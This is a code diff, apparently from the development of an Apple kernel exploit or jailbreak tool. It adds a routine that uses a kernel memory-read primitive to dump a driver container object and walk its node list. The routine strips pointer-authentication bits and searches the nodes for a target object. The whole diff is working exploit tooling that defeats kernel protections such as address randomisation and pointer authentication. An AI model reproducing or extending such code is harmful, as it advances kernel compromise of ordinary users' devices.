@@ -1890,7 +1890,7 @@ typedef struct {
     // first 0x40 bytes: vtable-zone hit -> resource/uc/hints; table shape
     // (slots@+0 plausible + small mask@+8) -> container. All targeted,
     // ~600 reads.
-    uint64_t chaseSlots = 0, chaseMask = 0;
+    uint64_t chaseSlots = 0, chaseMask = 0, chaseContainerObj = 0;
     NSMutableArray<NSNumber *> *chaseResources = [NSMutableArray array];
     if (anedProc) {
         // LINK VAs (+slide at runtime) -- beta84 shipped slide+0xb887300
@@ -2101,6 +2101,7 @@ typedef struct {
                 if (goodNodes >= 2) {
                     chaseSlots = slots0;
                     chaseMask = mask0;
+                    chaseContainerObj = t;
                     [self routeBCrumb:[NSString stringWithFormat:
                         @"ROUTE-B %@ chase[%lu] CONTAINER obj=%@ slots=%@ "
                         "mask=%llu", tag, (unsigned long)classified,
@@ -2542,6 +2543,44 @@ typedef struct {
         [self routeBCrumb:[NSString stringWithFormat:
             @"ROUTE-B %@ using chased container slots=%@ mask=%llu", tag,
             KRWHex64(slots), (unsigned long long)mask]];
+        // beta100: THE NODE LIST. Kext trace (session23): the container's
+        // node list lives at container+0x668..0x6a8, 16-byte stride --
+        // we've read slots(+0)/mask(+8) every run and never looked there.
+        // Dump container+0x600..0x800 and walk 16B-stride nodes through
+        // 0x6a8, resource-cand checking each node field.
+        if (chaseContainerObj) {
+            uint64_t cobj = chaseContainerObj;
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ cnode container=%@", tag, KRWHex64(cobj)]];
+            for (size_t off = 0x600; off <= 0x800; off += 8) {
+                uint64_t w = 0;
+                [self routeBReadQword:cobj + off value:&w];
+                if (w)
+                    [self emit:[NSString stringWithFormat:
+                        @"ROUTE-B %@ cnode +0x%03zx=%@", tag, off,
+                        KRWHex64(w)]];
+            }
+            for (size_t off = 0x668; off <= 0x6a8; off += 0x10) {
+                uint64_t n0 = 0, n1 = 0;
+                [self routeBReadQword:cobj + off value:&n0];
+                [self routeBReadQword:cobj + off + 8 value:&n1];
+                uint64_t node = RouteBStripPAC(n0);
+                if (!RouteBIsKernelVA(node)) continue;
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ cnode-list +0x%03zx n0=%@ n1=%@",
+                    tag, off, KRWHex64(n0), KRWHex64(n1)]];
+                for (size_t j = 0; j < 8; j += 1) {
+                    uint64_t hw = 0;
+                    [self routeBReadQword:node + j * 8 value:&hw];
+                    if (hw)
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ cnode[%@] +%02zx=%@", tag,
+                            KRWHex64(node), j * 8, KRWHex64(hw)]];
+                }
+                uint64_t hit = [self routeBCheckANEObject:node tag:tag];
+                if (hit && !uc) uc = hit;
+            }
+        }
     } else {
         uint64_t hints = [self routeBReadStrip:uc + 0x80];
         uint64_t container = hints ? [self routeBReadStrip:hints + 0x80] : 0;
